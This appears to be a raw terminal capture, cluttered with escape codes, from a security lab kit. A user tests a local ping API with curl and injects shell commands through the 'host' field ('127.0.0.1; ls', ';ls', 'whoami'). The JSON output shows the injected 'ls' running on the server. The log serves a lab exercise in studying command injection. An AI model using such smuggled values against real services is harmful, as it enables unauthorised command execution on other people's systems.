+[?2004l[?2004h> ^C[?2004l[?2004h[?2004l
+]666;vte.shell.postexec=130\]7;file://klmn3530/home/lpsb/segcomp/segcomp2026-tf/lab-kit\]0;lpsb@klmn3530:~/segcomp/segcomp2026-tf/lab-kit\]666;vte.shell.precmd!\[?2004h]0;lpsb@klmn3530: ~/segcomp/segcomp2026-tf/lab-kit[01;32mlpsb@klmn3530[00m:[01;34m~/segcomp/segcomp2026-tf/lab-kit[00m$ curl -X POST http://127.0.0.1:4001/api/ping   -H 'Content-Type: application/json'   -d '{"host":"'"}' | jq . 
+
+
+
+
+[A[A[A[A[A[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C(
+[K
+[K
+[K
+[K
+[K[A[A[A[A[A[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[Clocal host)"}' | jq .[A[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C127.0.0.1 (local[10@ host)"}' [C[C[C[C[C[C[A[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[Cgithub.com"}' | jq .[K[A[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[Coogle
+[C[C[C[C[C[A[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C8.8.8.8"}' | jq .[K[A[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C127.0.0.1"}' | jq .[A[A]0;lpsb@klmn3530: ~/segcomp/segcomp2026-tf/lab-kit[01;32mlpsb@klmn3530[00m:[01;34m~/segcomp/segcomp2026-tf/lab-kit[00m$ exit[K
+[K
+[K[A[A[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[Ccurl -X POST http://127.0.0.1:4001/api/ping   -H 'Content-Type: application/json'   -d '{"host":"127.0.0.1"}' | jq .[A[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C8.8.8.8"}' | jq [2P.[A[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[Cgoogle.com"}' | jq .[A[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C8.8.8.8"}' | jq .[K[A[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C127.0.0.1"}' | jq .[A[A]0;lpsb@klmn3530: ~/segcomp/segcomp2026-tf/lab-kit[01;32mlpsb@klmn3530[00m:[01;34m~/segcomp/segcomp2026-tf/lab-kit[00m$ exit[K
+[K
+[K[A[A[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[Csudo docker compose up -d --force-recreate netcheck[A]0;lpsb@klmn3530: ~/segcomp/segcomp2026-tf/lab-kit[01;32mlpsb@klmn3530[00m:[01;34m~/segcomp/segcomp2026-tf/lab-kit[00m$ curl -X POST http://127.0.0.1:4001/api/ping   -H 'Content-Type: application/json'   -d '{"host":"127.0.0.1; echo \"==========\n\"; ls -la"}' | jq -r '.stdout, .stderr'[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[Cwhoami[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[8P[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[27Phello\""}' | jq .[A[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[Cls"}'[12P[C[C[C[C[C[C[C[A[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[2P;ls"}' | jq .
+[K[A[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[1P[C[C[C[C[C[C[C[C[C[C[C[C[1P'[C[C[C[C[C[C[C[C[C[C[1@ls[C[C[C[C[C[C[C[C[C[C[1@;[C[C[C[C[C[C[C[C[C[C[C[C127.0.0.1; ls"}' | jq .[A[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[2P;ls"}' | jq .
+[K[A[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[1P[C[C[C[C[C[C[C[C[C[C[C[C[1P'[C[C[C[C[C[C[C[C[C[C([C[C[C[C[C[C[C[C[C[C'[C[C[C[C[C[C[C[C[C[C[1@ls[C[C[C[C[C[C[C[C[C[C
+[?2004l]133;C\]666;vte.shell.preexec!\  % Total    % Received % Xferd  Average Speed  Time    Time    Time   Current
+                                 Dload  Upload  Total   Spent   Left   Speed
+  0      0   0      0   0      0      0      0                              0100    221 100    208 100     13  17518   1094                              0100    221 100    208 100     13  17365   1085                              0100    221 100    208 100     13  17127   1070                              0
+[1;39m{[0m
+  [1;34m"ok"[0m[1;39m:[0m [0;39mfalse[0m[1;39m,[0m
+  [1;34m"command"[0m[1;39m:[0m [0;32m"ping -c 1 -W 2 ls"[0m[1;39m,[0m
+  [1;34m"stdout"[0m[1;39m:[0m [0;32m""[0m[1;39m,[0m
+  [1;34m"stderr"[0m[1;39m:[0m [0;32m"ping: ls: Temporary failure in name resolution\n"[0m[1;39m,[0m
+  [1;34m"error"[0m[1;39m:[0m [0;32m"Command failed: ping -c 1 -W 2 ls\nping: ls: Temporary failure in name resolution\n"[0m
+[1;39m}[0m
+]666;vte.shell.postexec=0\]7;file://klmn3530/home/lpsb/segcomp/segcomp2026-tf/lab-kit\]0;lpsb@klmn3530:~/segcomp/segcomp2026-tf/lab-kit\]666;vte.shell.precmd!\[?2004h]0;lpsb@klmn3530: ~/segcomp/segcomp2026-tf/lab-kit[01;32mlpsb@klmn3530[00m:[01;34m~/segcomp/segcomp2026-tf/lab-kit[00m$ curl -X POST http://127.0.0.1:4001/api/ping   -H 'Content-Type: application/json'   -d '{"host":"ls"}' | jq .[1P'
+
+
+
+
+[A[A[A[A[A[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C(
+[K
+[K
+[K
+[K
+[K[A[A[A[A[A[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C'
+
+
+
+
+[A[A[A[A[A[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[1@ls
+[K
+[K
+[K
+[K
+[K[A[A[A[A[A[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[1@;
+[?2004l]133;C\]666;vte.shell.preexec!\  % Total    % Received % Xferd  Average Speed  Time    Time    Time   Current
+                                 Dload  Upload  Total   Spent   Left   Speed
+  0      0   0      0   0      0      0      0                              0100    187 100    173 100     14  13645   1104                              0100    187 100    173 100     14  13447   1088                              0100    187 100    173 100     14  13276   1074                              0
+[1;39m{[0m
+  [1;34m"ok"[0m[1;39m:[0m [0;39mtrue[0m[1;39m,[0m
+  [1;34m"command"[0m[1;39m:[0m [0;32m"ping -c 1 -W 2 ;ls"[0m[1;39m,[0m
+  [1;34m"stdout"[0m[1;39m:[0m [0;32m"node_modules\npackage-lock.json\npackage.json\nserver.js\n"[0m[1;39m,[0m
+  [1;34m"stderr"[0m[1;39m:[0m [0;32m"ping: usage error: Destination address required\n"[0m
+[1;39m}[0m
+]666;vte.shell.postexec=0\]7;file://klmn3530/home/lpsb/segcomp/segcomp2026-tf/lab-kit\]0;lpsb@klmn3530:~/segcomp/segcomp2026-tf/lab-kit\]666;vte.shell.precmd!\[?2004h]0;lpsb@klmn3530: ~/segcomp/segcomp2026-tf/lab-kit[01;32mlpsb@klmn3530[00m:[01;34m~/segcomp/segcomp2026-tf/lab-kit[00m$ curl -X POST http://127.0.0.1:4001/api/ping   -H 'Content-Type: application/json'   -d '{"host":";ls"}' | jq .[1P[C[C[C[C[C[C[C[C[C[C[C[C[1P'
+
+
+
+
+[A[A[A[A[A[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C(
+[K
+[K
+[K
+[K
+[K[A[A[A[A[A[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[Clocal host)"}' | jq .[A[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C127.0.0.1 (local[10@ host)"}' [C[C[C[C[C[C[A[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[Cgithub.com"}' | jq .[K[A[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[Coogle
+[C[C[C[C[C[A[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C8.8.8.8"}' | jq .[K[A[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C127.0.0.1"}' | jq .[A[A]0;lpsb@klmn3530: ~/segcomp/segcomp2026-tf/lab-kit[01;32mlpsb@klmn3530[00m:[01;34m~/segcomp/segcomp2026-tf/lab-kit[00m$ exit[K
+[K
+[K[A[A[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[Csudo docker compose up -d --force-recreate netcheck[A]0;lpsb@klmn3530: ~/segcomp/segcomp2026-tf/lab-kit[01;32mlpsb@klmn3530[00m:[01;34m~/segcomp/segcomp2026-tf/lab-kit[00m$ curl -X POST http://127.0.0.1:4001/api/ping   -H 'Content-Type: application/json'   -d '{"host":"127.0.0.1; echo \"==========\n\"; ls -la"}' | jq -r '.stdout, .stderr'[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[Cwhoami[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[8P[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[27Phello\""}' | jq .[A[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[Cls"}'[12P[C[C[C[C[C[C[C[A[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[2P;ls"}' | jq .
+[K[A[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[1P[C[C[C[C[C[C[C[C[C[C[C[C[1P'[C[C[C[C[C[C[C[C[C[C([C[C[C[C[C[C[C[C[C[Clocal host)"}' | jq .[A[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[4P"}' | jq .
+[K[A[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C'[C[C[C[C[C[C[C[C[C[C[1@ls[C[C[C[C[C[C[C[C[C[C[1@;[C[C[C[C[C[C[C[C[C[C[C[C127.0.0.1; ls"}' | jq .
+[?2004l]133;C\]666;vte.shell.preexec!\  % Total    % Received % Xferd  Average Speed  Time    Time    Time   Current
+                                 Dload  Upload  Total   Spent   Left   Speed
+  0      0   0      0   0      0      0      0                              0100    415 100    391 100     24  35977   2208                              0100    415 100    391 100     24  35513   2179                              0100    415 100    391 100     24  34923   2143                              0
+[1;39m{[0m
+  [1;34m"ok"[0m[1;39m:[0m [0;39mtrue[0m[1;39m,[0m
+  [1;34m"command"[0m[1;39m:[0m [0;32m"ping -c 1 -W 2 127.0.0.1; ls"[0m[1;39m,[0m
+  [1;34m"stdout"[0m[1;39m:[0m [0;32m"PING 127.0.0.1 (127.0.0.1) 56(84) bytes of data.\n64 bytes from 127.0.0.1: icmp_seq=1 ttl=64 time=0.055 ms\n\n--- 127.0.0.1 ping statistics ---\n1 packets transmitted, 1 received, 0% packet loss, time 0ms\nrtt min/avg/max/mdev = 0.055/0.055/0.055/0.000 ms\nnode_modules\npackage-lock.json\npackage.json\nserver.js\n"[0m[1;39m,[0m
+  [1;34m"stderr"[0m[1;39m:[0m [0;32m""[0m
+[1;39m}[0m
+]666;vte.shell.postexec=0\]7;file://klmn3530/home/lpsb/segcomp/segcomp2026-tf/lab-kit\]0;lpsb@klmn3530:~/segcomp/segcomp2026-tf/lab-kit\]666;vte.shell.precmd!\[?2004h]0;lpsb@klmn3530: ~/segcomp/segcomp2026-tf/lab-kit[01;32mlpsb@klmn3530[00m:[01;34m~/segcomp/segcomp2026-tf/lab-kit[00m$ curl -X POST http://127.0.0.1:4001/api/ping   -H 'Content-Type: application/json'   -d '{"host":"127.0.0.1; ls"}' | jq .[A[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[2P;ls"}' | jq .
+[K[A[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[1P[C[C[C[C[C[C[C[C[C[C[C[C[1P'
+
+
+
+
+[A[A[A[A[A[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C(
+[K
+[K
+[K
+[K
+[K[A[A[A[A[A[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[Clocal host)"}' | jq .[A[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C127.0.0.1 (local[10@ host)"}' [C[C[C[C[C[C[A[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[Cgithub.com"}' | jq .[K[A[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[Coogle
+[C[C[C[C[C[A[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C8.8.8.8"}' | jq .[K[A[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C127.0.0.1"}' | jq .[A[A]0;lpsb@klmn3530: ~/segcomp/segcomp2026-tf/lab-kit[01;32mlpsb@klmn3530[00m:[01;34m~/segcomp/segcomp2026-tf/lab-kit[00m$ exit[K
+[K
+[K[A[A[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[Csudo docker compose up -d --force-recreate netcheck[A]0;lpsb@klmn3530: ~/segcomp/segcomp2026-tf/lab-kit[01;32mlpsb@klmn3530[00m:[01;34m~/segcomp/segcomp2026-tf/lab-kit[00m$ curl -X POST http://127.0.0.1:4001/api/ping   -H 'Content-Type: application/json'   -d '{"host":"127.0.0.1; echo \"==========\n\"; ls -la"}' | jq -r '.stdout, .stderr'[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[Cwhoami[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[8P[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[27Phello\""}' | jq .[A[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[Cls"}'[12P[C[C[C[C[C[C[C[A[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[2P;ls"}' | jq .
+[K[A[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[1P[C[C[C[C[C[C[C[C[C[C[C[C[1@;[C[C[C[C[C[C[C[C[C[C[C[C127.0.0.1; ls"}' | jq .[A[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[Cecho [12@\"hello\""}'[C[C[C[C[C[C[C[A[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[Cls"}'[12P[C[C[C[C[C[C[C[A[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[2P;ls"}' | jq .
+[K[A[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C127.0.0.1; ls"}' | jq .[A[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[Cecho [12@\"hello\""}'[C[C[C[C[C[C[C[A[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[Cls"}'[12P[C[C[C[C[C[C[C
+[?2004l]133;C\]666;vte.shell.preexec!\  % Total    % Received % Xferd  Average Speed  Time    Time    Time   Current
+                                 Dload  Upload  Total   Spent   Left   Speed
+  0      0   0      0   0      0      0      0                              0100    415 100    391 100     24  38909   2388                              0100    415 100    391 100     24  38472   2361                              0100    415 100    391 100     24  37928   2328                              0
+[1;39m{[0m
+  [1;34m"ok"[0m[1;39m:[0m [0;39mtrue[0m[1;39m,[0m
+  [1;34m"command"[0m[1;39m:[0m [0;32m"ping -c 1 -W 2 127.0.0.1; ls"[0m[1;39m,[0m
+  [1;34m"stdout"[0m[1;39m:[0m [0;32m"PING 127.0.0.1 (127.0.0.1) 56(84) bytes of data.\n64 bytes from 127.0.0.1: icmp_seq=1 ttl=64 time=0.046 ms\n\n--- 127.0.0.1 ping statistics ---\n1 packets transmitted, 1 received, 0% packet loss, time 0ms\nrtt min/avg/max/mdev = 0.046/0.046/0.046/0.000 ms\nnode_modules\npackage-lock.json\npackage.json\nserver.js\n"[0m[1;39m,[0m
+  [1;34m"stderr"[0m[1;39m:[0m [0;32m""[0m
+[1;39m}[0m
+]666;vte.shell.postexec=0\]7;file://klmn3530/home/lpsb/segcomp/segcomp2026-tf/lab-kit\]0;lpsb@klmn3530:~/segcomp/segcomp2026-tf/lab-kit\]666;vte.shell.precmd!\[?2004h]0;lpsb@klmn3530: ~/segcomp/segcomp2026-tf/lab-kit[01;32mlpsb@klmn3530[00m:[01;34m~/segcomp/segcomp2026-tf/lab-kit[00m$ curl -X POST http://127.0.0.1:4001/api/ping   -H 'Content-Type: application/json'   -d '{"host":"127.0.0.1; ls"}' | jq .[A[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[2P;ls"}' | jq .
+[K[A[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[1P[C[C[C[C[C[C[C[C[C[C[C[C[1P'
+
+
+
+
+[A[A[A[A[A[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C(
+[K
+[K
+[K
+[K
+[K[A[A[A[A[A[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[Clocal host)"}' | jq .[A[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C127.0.0.1 (local[10@ host)"}' [C[C[C[C[C[C[A[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[Cgithub.com"}' | jq .[K[A[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[Coogle
+[C[C[C[C[C[A[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C8.8.8.8"}' | jq .[K[A[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C127.0.0.1"}' | jq .[A[A]0;lpsb@klmn3530: ~/segcomp/segcomp2026-tf/lab-kit[01;32mlpsb@klmn3530[00m:[01;34m~/segcomp/segcomp2026-tf/lab-kit[00m$ exit[K
+[K
